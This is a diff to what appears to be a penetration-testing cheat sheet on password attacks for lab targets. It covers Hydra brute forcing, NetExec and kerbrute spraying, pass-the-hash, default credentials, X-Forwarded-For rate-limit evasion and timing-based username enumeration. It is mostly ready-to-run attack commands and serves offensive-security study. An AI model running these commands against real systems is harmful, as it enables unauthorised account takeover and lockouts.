@@ -46,7 +46,8 @@ Automated credential testing against authentication interfaces. Covers Hydra and
 | `/usr/share/seclists/Passwords/Common-Credentials/2023-200_most_used_passwords.txt` | Top 200 common passwords |
 | `/usr/share/seclists/Usernames/top-usernames-shortlist.txt` | Common usernames (quick) |
 | `/usr/share/seclists/Usernames/xato-net-10-million-usernames.txt` | 10M usernames (thorough) |
-| `/usr/share/seclists/Passwords/Default-Credentials/default-passwords.txt` | Default device credentials |
+| `/usr/share/seclists/Passwords/Default-Credentials/default-passwords.txt` | Default device **passwords only** (one per line) — use with `-P`, not `-C` |
+| `/usr/share/seclists/Passwords/Default-Credentials/<svc>-betterdefaultpasslist.txt` | `user:pass` **combo** lists for `hydra -C` — `ftp`, `ssh`, `telnet`, `tomcat`, `mssql`, `oracle` |
 
 ---
 
@@ -76,8 +77,8 @@ cewl https://www.example.com -d 3 -m 5 -w cewl_wordlist.txt
 ### Filter Wordlist by Password Policy
 
 ```bash
-# Download base list
-wget https://raw.githubusercontent.com/danielmiessler/SecLists/master/Passwords/darkweb2017-top10000.txt
+# Base list — already in SecLists on Kali (renamed; the old raw GitHub path is gone)
+cp /usr/share/seclists/Passwords/Common-Credentials/darkweb2017_top-10000.txt darkweb2017-top10000.txt
 
 # Apply policy filters. NOTE: never do `grep ... file > file` — the shell truncates
 # `file` (via >) BEFORE grep reads it, wiping your list. Pipe, or write a NEW file each step.
@@ -91,7 +92,8 @@ grep -E '^.{8,}$' darkweb2017-top10000.txt \
 grep -E '^.{8,}$' darkweb2017-top10000.txt > f1.txt   # min 8 chars
 grep -E '[A-Z]' f1.txt > f2.txt                        # must have uppercase
 grep -E '[a-z]' f2.txt > f3.txt                        # must have lowercase
-grep -E '[0-9]' f3.txt > final_wordlist.txt            # must have digit
+grep -E '[0-9]' f3.txt > f4.txt                        # must have digit
+grep -E '([!@#$%^&*].*){2,}' f4.txt > final_wordlist.txt  # two special characters (match the one-liner)
 ```
 
 ---
@@ -136,7 +138,11 @@ hydra -l admin -P /usr/share/wordlists/rockyou.txt ftp://10.129.x.x
 ### SMB
 
 ```bash
-hydra -L users.txt -P passwords.txt smb://10.129.x.x
+# `smb` is SMBv1-only, so it fails against modern Windows where SMBv1 is disabled.
+# Hydra 9.5+ ships `smb2` (libsmbclient):
+hydra -L users.txt -P passwords.txt smb2://10.129.x.x
+hydra -L users.txt -P passwords.txt smb://10.129.x.x     # legacy / SMBv1-only targets
+# For AD, NetExec is usually the better tool (lockout-aware, see below)
 ```
 
 ### RDP
@@ -159,8 +165,8 @@ Basic Auth header decoded: `Authorization: Basic YWxpY2U6c2VjcmV0` → `alice:se
 # Syntax: http-post-form "/path:param1=^USER^&param2=^PASS^:F=<failure_string>"
 hydra -l admin -P /usr/share/wordlists/rockyou.txt 10.129.x.x http-post-form "/login.php:username=^USER^&password=^PASS^:F=Invalid credentials"
 
-# With cookie
-hydra -l admin -P passwords.txt 10.129.x.x http-post-form "/login:user=^USER^&pass=^PASS^:F=Login failed:H=Cookie: session=abc123"
+# With a cookie — the ':' inside a header value MUST be escaped as '\:' (options are ':'-separated)
+hydra -l admin -P passwords.txt 10.129.x.x http-post-form "/login:user=^USER^&pass=^PASS^:F=Login failed:H=Cookie\: session=abc123"
 ```
 
 ### HTTP GET Form
@@ -252,35 +258,37 @@ kerbrute passwordspray -d inlanefreight.htb --dc 172.16.5.5 users.txt 'Welcome1'
 kerbrute userenum -d inlanefreight.htb --dc 172.16.5.5 users.txt -o valid_users.txt
 ```
 
-> [!note] Kerbrute username enum generates `4768` (TGT requests) in the DC event log but NOT `4625` (failed login) — much quieter than LDAP-based enumeration. Still visible to a tuned SIEM.
+> [!note] Kerbrute `userenum` never sends a password, so it generates no `4625` and doesn't touch `badPwdCount`. It's quieter than LDAP/SMB enumeration, though Kerberos auditing still records the TGT requests (`4768`).
+>
+> **`bruteuser` / `passwordspray` are different:** each wrong password is a failed pre-auth (`4771`) and **does increment `badPwdCount`**, which counts toward lockout exactly like an SMB failure. "One password per spray" is what keeps it lockout-safe, not the Kerberos transport.
 
-### CrackMapExec Password Spraying
+### NetExec Password Spraying
 
 Safe AD spraying: one password per lockout observation window across all accounts.
 
-> [!note] CrackMapExec is unmaintained — its successor is **netexec** (`nxc`), a drop-in replacement (`nxc smb …` accepts the same flags). Also `-H` takes hash value(s), not a filename — feed hashes inline (`-H <hash>`) or via a wrapper loop, not `-H file.txt`.
+> [!note] CrackMapExec is unmaintained; use its successor **NetExec** (`nxc`), which takes the same flags. In NetExec, `-u`, `-p` and `-H` all accept **values or files** (`nxc smb -h`: "NTLM hash(es) or file(s) containing NTLM hashes"), so `-H hashes.txt` works.
 
 ```bash
 # Spray one password across all users
-crackmapexec smb 172.16.5.5 -u users.txt -p 'Welcome1' --continue-on-success
+nxc smb 172.16.5.5 -u users.txt -p 'Welcome1' --continue-on-success
 
 # Spray multiple targets from a list
-crackmapexec smb targets.txt -u users.txt -p 'Spring2024!' --continue-on-success
+nxc smb targets.txt -u users.txt -p 'Spring2024!' --continue-on-success
 
 # Check lockout policy first
-crackmapexec smb 172.16.5.5 -u forend -p Klmcargo2 --pass-pol
+nxc smb 172.16.5.5 -u forend -p Klmcargo2 --pass-pol
 
-# Spray with hash (PTH)
-crackmapexec smb 172.16.5.5 -u users.txt -H ntlm_hash.txt --continue-on-success
+# Spray with hash (PTH) — a file of NT hashes is fine
+nxc smb 172.16.5.5 -u users.txt -H ntlm_hashes.txt --continue-on-success
 
 # Local admin spray
-crackmapexec smb 172.16.5.0/24 -u administrator -p 'Password123' --local-auth --continue-on-success
+nxc smb 172.16.5.0/24 -u administrator -p 'Password123' --local-auth --continue-on-success
 ```
 
 **Safe spraying strategy:**
-1. Enumerate lockout threshold: `crackmapexec smb <DC> -u user -p pass --pass-pol`
+1. Enumerate lockout threshold: `nxc smb <DC> -u user -p pass --pass-pol`
 2. Set attempts to `threshold - 1` per window (usually spray once every 30-60 min)
-3. Use `--continue-on-success` so CME doesn't stop on first hit
+3. Use `--continue-on-success` so nxc doesn't stop on first hit
 4. Track time between sprays — lockout observation window is typically 30 minutes
 
 ---
@@ -292,7 +300,9 @@ crackmapexec smb 172.16.5.0/24 -u administrator -p 'Password123' --local-auth --
 # https://github.com/ihebski/DefaultCreds-cheat-sheet
 # /usr/share/seclists/Passwords/Default-Credentials/
 
-hydra -C /usr/share/seclists/Passwords/Default-Credentials/default-passwords.txt 10.129.x.x http-get /
+# -C needs a user:pass COMBO list — default-passwords.txt is passwords only (use it with -L/-P)
+hydra -C /usr/share/seclists/Passwords/Default-Credentials/tomcat-betterdefaultpasslist.txt -s 8080 10.129.x.x http-get /manager/html
+hydra -C /usr/share/seclists/Passwords/Default-Credentials/ssh-betterdefaultpasslist.txt ssh://10.129.x.x
 ```
 
 Common defaults to try manually:
@@ -301,8 +311,8 @@ Common defaults to try manually:
 |---|---|
 | Routers | `admin:admin`, `admin:password`, `admin:` |
 | Tomcat | `tomcat:tomcat`, `admin:admin`, `tomcat:s3cret` |
-| Jenkins | `admin:admin`, `admin:password` |
-| IPMI | `ADMIN:ADMIN` |
+| Jenkins | none: the setup wizard writes a random `initialAdminPassword` (`/var/lib/jenkins/secrets/`). Admins who *chose* `admin:admin` are a guess, not a default |
+| IPMI | Supermicro `ADMIN:ADMIN` (older boards), Dell iDRAC `root:calvin`, HPE iLO random per-unit — see [[Attacking Common Services]] |
 | Printers | `admin:admin`, `admin:1234` |
 | MySQL | `root:` (empty), `root:root` |
 
@@ -352,15 +362,18 @@ curl -s -X POST http://10.129.x.x/login -d "username=baduser&password=badpass" |
 Some apps rate-limit by IP using headers like `X-Forwarded-For` or `X-Real-IP` rather than the actual source IP. Rotating the header value resets the rate limit counter.
 
 ```bash
-# Hydra — inject rotating X-Forwarded-For with each attempt
-# (Hydra doesn't natively rotate headers — use ffuf instead)
+# Hydra DOES rotate it natively: ^RAND_IP^ in a header option is a fresh random IP per request
+# (from `hydra -U http-post-form`; note the escaped '\:' in the header value)
+hydra -l admin -P passwords.txt 10.129.x.x http-post-form \
+  "/login:username=^USER^&password=^PASS^:F=Invalid:H=X-Forwarded-For\: ^RAND_IP^"
 
 # ffuf — set X-Forwarded-For to FUZZ value alongside password attempt
 # Create a numbered IP list first
 seq 1 10000 | awk '{print "10.0."int($1/256)"."$1%256}' > fake_ips.txt
 
-# Spray passwords with rotating IP header (use -H with FUZZ in two positions)
-ffuf -w passwords.txt:PASS -w fake_ips.txt:IP \
+# Spray passwords with rotating IP header — -mode pitchfork pairs password N with IP N
+# (the default clusterbomb would send EVERY password from EVERY IP: 10,000× the requests)
+ffuf -w passwords.txt:PASS -w fake_ips.txt:IP -mode pitchfork \
   -X POST -d "username=admin&password=PASS" \
   -H "Content-Type: application/x-www-form-urlencoded" \
   -H "X-Forwarded-For: IP" \
@@ -445,8 +458,10 @@ ffuf -w /usr/share/seclists/Usernames/xato-net-10-million-usernames.txt -X POST 
 # ffuf -t 1 (single thread) for accurate timing comparison
 ffuf -w usernames.txt -X POST -d "username=FUZZ&password=wrongpass" \
   -H "Content-Type: application/x-www-form-urlencoded" \
-  -u http://10.129.x.x/login -t 1 -v 2>&1 | grep -E "FUZZ|time"
-# Look for outliers: response times 100-500ms above baseline indicate valid users
+  -u http://10.129.x.x/login -t 1 -mc all -of json -o timing.json
+jq -r '.results | sort_by(.duration) | reverse | .[:10][] | "\(.duration/1000000|floor)ms \(.input.FUZZ)"' timing.json
+# ffuf records each request's duration (ns) in its JSON output. Outliers 100-500 ms above
+# the baseline suggest valid users. Re-test the top hits a few times, since network jitter is real.
 ```
 
 ### Brute Force After Username Enumeration
@@ -464,13 +479,17 @@ ffuf -w passwords.txt -X POST -d "username=admin&password=FUZZ" -H "Content-Type
 hydra -l root -P /usr/share/wordlists/rockyou.txt ssh://<target>
 hydra -l admin -P rockyou.txt ftp://<target>
 
-# HTTP POST form (F = failure string)
+# HTTP POST form (F = failure string; escape ':' in header values as '\:')
 hydra -l admin -P pass.txt <target> http-post-form "/login:username=^USER^&password=^PASS^:F=Invalid"
+hydra -l admin -P pass.txt <target> http-post-form "/login:username=^USER^&password=^PASS^:F=Invalid:H=X-Forwarded-For\: ^RAND_IP^"   # rate-limit rotation
+
+# SMB on modern Windows (smb = SMBv1 only)
+hydra -L users.txt -P pass.txt smb2://<target>
 
 # AD username enum (quiet — AS-REQ, no 4625)
 kerbrute userenum -d <domain> --dc <dc-ip> /usr/share/seclists/Usernames/xato-net-10-million-usernames.txt
 
-# AD password spray (lockout-safe: one pw, many users)
+# AD password spray (lockout-safe ONLY at one pw per window — kerbrute failures still count toward lockout)
 nxc smb <dc-ip> -u users.txt -p 'Welcome1' --continue-on-success
 kerbrute passwordspray -d <domain> --dc <dc-ip> users.txt 'Welcome1'
 
@@ -497,5 +516,5 @@ patator http_fuzz url=http://<target>/login method=POST body='_token=_C_&email=a
 ---
 
 *Created: 2026-02-27*
-*Updated: 2026-09-01*
-*Model: claude-opus-5*
+*Updated: 2026-10-11*
+*Model: claude-opus-5-5*
